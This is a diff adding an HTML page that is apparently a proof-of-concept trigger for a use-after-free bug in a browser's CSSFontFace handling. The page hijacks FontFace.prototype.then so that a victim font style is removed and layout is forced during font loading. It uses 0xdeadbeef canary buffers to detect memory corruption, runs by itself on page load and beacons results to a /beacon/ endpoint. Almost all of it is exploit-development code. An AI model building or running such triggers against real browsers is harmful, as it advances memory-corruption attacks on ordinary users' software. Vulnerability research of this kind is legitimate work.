@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl"><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>V994b-mod — CSSFontFace UAF diag (2 faces, rAF iters, canary, no grooming)</title>
+<style>body{background:#090b10;color:#e6edf3;font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;padding:16px}
+h1{font-size:18px;color:#7ee787}pre{background:#0d1117;border:1px solid #22303f;border-radius:8px;padding:8px;font-size:11px;white-space:pre-wrap;max-height:500px;overflow:auto}
+.ok{color:#7ee787}.bad{color:#ff7b72}.warn{color:#d2a8ff}
+button{background:#1b2a3f;color:#9ecbff;border:1px solid #2d3a4d;padding:12px 24px;font-size:16px;border-radius:8px;cursor:pointer;margin:8px 0}
+</style></head><body>
+<h1>V994b-mod — CSSFontFace UAF diagnostic (2 faces, canary, 10 rAF iters)</h1>
+<div id="st" class="bad">جارٍ...</div>
+<button onclick="runDiag()">تشغيل Diagnostic</button>
+<pre id="out"></pre>
+<script>
+function qs(name, def) {
+  var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : def;
+}
+var RUN = qs('cb', '994bz');
+var MAX_ITERS = 10;
+
+function bk(tag, body) {
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + tag + '?d=' + encodeURIComponent(body) + '&t=' + Date.now() + '&s=1&run=' + RUN;
+  } catch(e) {}
+}
+function say(s) { var o = document.getElementById('out'); if(o) o.textContent += s + '\n'; }
+
+var results = [];
+
+function canaryChecksum(arr) {
+  var sum = 0;
+  for (var i = 0; i < arr.length; i++) {
+    var u32 = new Uint32Array(arr[i]);
+    for (var j = 0; j < u32.length; j++) sum = (sum ^ u32[j]) >>> 0;
+  }
+  return sum >>> 0;
+}
+
+function createCanary() {
+  var arr = [];
+  for (var i = 0; i < 100; i++) {
+    var ab = new ArrayBuffer(400);
+    var u32 = new Uint32Array(ab);
+    for (var j = 0; j < u32.length; j++) u32[j] = 0xdeadbeef;
+    arr.push(ab);
+  }
+  return arr;
+}
+
+function runOneIteration(iterNum) {
+  return new Promise(function(resolve) {
+    say('=== Iteration ' + (iterNum+1) + '/' + MAX_ITERS + ' ===');
+    bk('ITER', RUN + '|iter=' + (iterNum+1) + '/' + MAX_ITERS);
+
+    // Clean up
+    var oldStyle = document.getElementById('victim-style');
+    if (oldStyle) oldStyle.remove();
+
+    // Canary (no grooming)
+    var canary = createCanary();
+    var canaryBefore = canaryChecksum(canary);
+
+    // Step 1: Victim style
+    var style = document.createElement('style');
+    style.id = 'victim-style';
+    style.textContent = '@font-face { font-family: "victimFont' + iterNum + '"; src: url(/assets/fonts/p445-font.ttf) format("truetype"); }';
+    document.head.appendChild(style);
+
+    // Step 2: .then getter trigger
+    var getterCalled = 0;
+    var getterTimestamp = 0;
+    var styleRemoved = false;
+    var layoutForced = false;
+    var getterError = null;
+
+    Object.defineProperty(FontFace.prototype, 'then', {
+      get: function() {
+        getterCalled++;
+        getterTimestamp = performance.now();
+        try {
+          var el = document.getElementById('victim-style');
+          if (el) { el.remove(); styleRemoved = true; }
+        } catch(e) { getterError = String(e); }
+        try { document.body.offsetHeight; layoutForced = true; } catch(e) { if(!getterError) getterError = String(e); }
+        return undefined; // no throw
+      },
+      configurable: true
+    });
+
+    // Step 3: TWO FontFaces, different TTFs to ensure separate clients
+    var faceA = new FontFace('faceA_' + iterNum, 'url(/assets/fonts/p445-font.ttf)');
+    var faceB = new FontFace('faceB_' + iterNum, 'url(/assets/fonts/minimal.ttf)');
+    document.fonts.add(faceA);
+    document.fonts.add(faceB);
+
+    var fontsSizeBefore = document.fonts.size;
+    say('  fonts.size before=' + fontsSizeBefore);
+
+    // Step 4: trigger
+    var t0 = performance.now();
+    bk('TRIGGER', RUN + '|iter=' + (iterNum+1) + '|triggering');
+
+    faceA.load().then(function() {
+      var t1 = performance.now();
+      var fontsSizeAfter = document.fonts.size;
+      var canaryAfter = canaryChecksum(canary);
+      var unexpectedFontsSize = (fontsSizeAfter !== fontsSizeBefore - 0); // report actual; heuristic below
+      var faceBStatus = '';
+      try { faceBStatus = faceB.status; } catch(e) { faceBStatus = 'ERR:' + e; }
+
+      say('  resolved: timing=' + (t1-t0).toFixed(1) + 'ms getter@' + (getterTimestamp-t0).toFixed(1) + 'ms');
+      say('  getter=' + getterCalled + ' styleRemoved=' + styleRemoved + ' layoutForced=' + layoutForced + ' err=' + (getterError||'none'));
+      say('  faceA=' + faceA.status + ' faceB=' + faceBStatus);
+      say('  fonts.size before=' + fontsSizeBefore + ' after=' + fontsSizeAfter);
+      say('  canary before=' + canaryBefore + ' after=' + canaryAfter + ' changed=' + (canaryBefore !== canaryAfter));
+
+      var iterResult = {
+        iter: iterNum+1,
+        getterCount: getterCalled,
+        getterError: getterError,
+        styleRemoved: styleRemoved,
+        layoutForced: layoutForced,
+        faceAStatus: faceA.status,
+        faceBStatus: faceBStatus,
+        fontsSizeBefore: fontsSizeBefore,
+        fontsSizeAfter: fontsSizeAfter,
+        canaryBefore: canaryBefore,
+        canaryAfter: canaryAfter,
+        canaryChanged: (canaryBefore !== canaryAfter),
+        getterTiming: (getterTimestamp - t0).toFixed(1),
+        timing: (t1 - t0).toFixed(1)
+      };
+      results.push(iterResult);
+
+      bk('RESULT', RUN + '|iter=' + (iterNum+1)
+        + '|getterCount=' + getterCalled
+        + '|styleRemoved=' + (styleRemoved?1:0)
+        + '|layoutForced=' + (layoutForced?1:0)
+        + '|faceA=' + faceA.status
+        + '|faceB=' + faceBStatus
+        + '|fontsBefore=' + fontsSizeBefore
+        + '|fontsAfter=' + fontsSizeAfter
+        + '|canaryChanged=' + (canaryBefore !== canaryAfter ? 1 : 0)
+        + '|getterTiming=' + (getterTimestamp-t0).toFixed(1)
+        + '|timing=' + (t1-t0).toFixed(1)
+        + '|getterError=' + (getterError ? '1' : '0'));
+
+      try { document.fonts.delete(faceA); } catch(e) {}
+      try { document.fonts.delete(faceB); } catch(e) {}
+      var s = document.getElementById('victim-style'); if (s) s.remove();
+      resolve(iterResult);
+    }).catch(function(e) {
+      say('  faceA.load() rejected: ' + e);
+      bk('REJECTED', RUN + '|iter=' + (iterNum+1) + '|' + String(e).slice(0,120));
+      // still try to record canary after
+      var canaryAfter = canaryChecksum(canary);
+      results.push({iter: iterNum+1, error: String(e), canaryBefore: canaryBefore, canaryAfter: canaryAfter, canaryChanged: (canaryBefore !== canaryAfter), getterCount: getterCalled, fontsSizeBefore: fontsSizeBefore, fontsSizeAfter: document.fonts.size, faceAStatus: 'rejected', faceBStatus: (function(){try{return faceB.status}catch(x){return 'ERR'}})()});
+      try { document.fonts.delete(faceA); } catch(x) {}
+      try { document.fonts.delete(faceB); } catch(x) {}
+      var s = document.getElementById('victim-style'); if (s) s.remove();
+      resolve(results[results.length-1]);
+    });
+  });
+}
+
+function runAllIterations() {
+  var st = document.getElementById('st');
+  st.className = 'warn';
+  st.textContent = 'جارٍ...';
+  say('V994b-mod — 2 FontFaces (different TTF), 10 rAF iterations, canary 100x400B, no grooming');
+  bk('BOOT', RUN + '|V994b-mod|iters=' + MAX_ITERS + '|faces=2-diffTTF|canary=100x400|grooming=none');
+
+  var i = 0;
+  function next() {
+    if (i >= MAX_ITERS) return finish();
+    st.textContent = 'جارٍ... ' + (i+1) + '/' + MAX_ITERS;
+    requestAnimationFrame(function() {
+      runOneIteration(i).then(function() {
+        i++;
+        next();
+      });
+    });
+  }
+  next();
+}
+
+function finish() {
+  say('\n=== SUMMARY ===');
+  var getterTotal = 0, canaryChanges = 0, errors = 0, uafLikely = 0;
+  var fontsUnexpected = 0;
+  for (var r of results) {
+    if (r.error) errors++;
+    getterTotal += (r.getterCount || 0);
+    if (r.canaryChanged) canaryChanges++;
+    // UAF_LIKELY indicators: getterCount>1, fontsSize changed unexpectedly, canary changed
+    var unexpected = false;
+    if ((r.getterCount || 0) > 1) unexpected = true;
+    if (r.canaryChanged) unexpected = true;
+    // fonts size unexpected heuristic: after != before and no explicit delete of both except cleanup post-load? 
+    // we add 2 faces before load -> size increases by 2 typically; after load may stay same until delete.
+    // flag if fontsSizeAfter < fontsSizeBefore in a way suggesting premature removal
+    if (typeof r.fontsSizeBefore === 'number' && typeof r.fontsSizeAfter === 'number' && r.fontsSizeAfter < r.fontsSizeBefore) unexpected = true;
+    if (unexpected) uafLikely++;
+  }
+  say('Iterations: ' + results.length + '/' + MAX_ITERS);
+  say('getterTotal: ' + getterTotal + ' canaryChanges: ' + canaryChanges + ' errors/rejects: ' + errors + ' uafLikelyIters: ' + uafLikely);
+  for (var r of results) {
+    if (r.error) { say('  iter'+r.iter+': ERROR ' + String(r.error).slice(0,80)); continue; }
+    say('  iter'+r.iter+': getter='+r.getterCount+' canary='+(r.canaryChanged?'CHANGED':'ok')+' fonts '+r.fontsSizeBefore+'->'+r.fontsSizeAfter+' faceA='+r.faceAStatus+' faceB='+r.faceBStatus+' t='+r.timing+'ms');
+  }
+
+  var verdict = 'NO_TRIGGER';
+  if (getterTotal === 0) verdict = 'NO_TRIGGER';
+  else if (uafLikely > 0) verdict = 'UAF_LIKELY';
+  else verdict = 'UAF_UNCONFIRMED';
+
+  bk('SUMMARY', RUN + '|iters=' + results.length + '|getterTotal=' + getterTotal + '|canaryChanges=' + canaryChanges + '|uafLikelyIters=' + uafLikely + '|errors=' + errors);
+  bk('VERDICT', RUN + '|verdict=' + verdict);
+  bk('DONE', RUN + '|complete');
+
+  var st = document.getElementById('st');
+  st.className = (verdict === 'UAF_LIKELY') ? 'ok' : (verdict === 'NO_TRIGGER' ? 'bad' : 'warn');
+  st.textContent = verdict + ' (getter=' + getterTotal + ' canary=' + canaryChanges + ' uafLikelyIters=' + uafLikely + ')';
+  say('\nVERDICT: ' + verdict);
+}
+
+function runDiag() { runAllIterations(); }
+setTimeout(function(){ runDiag(); }, 800);
+</script>
+</body></html>
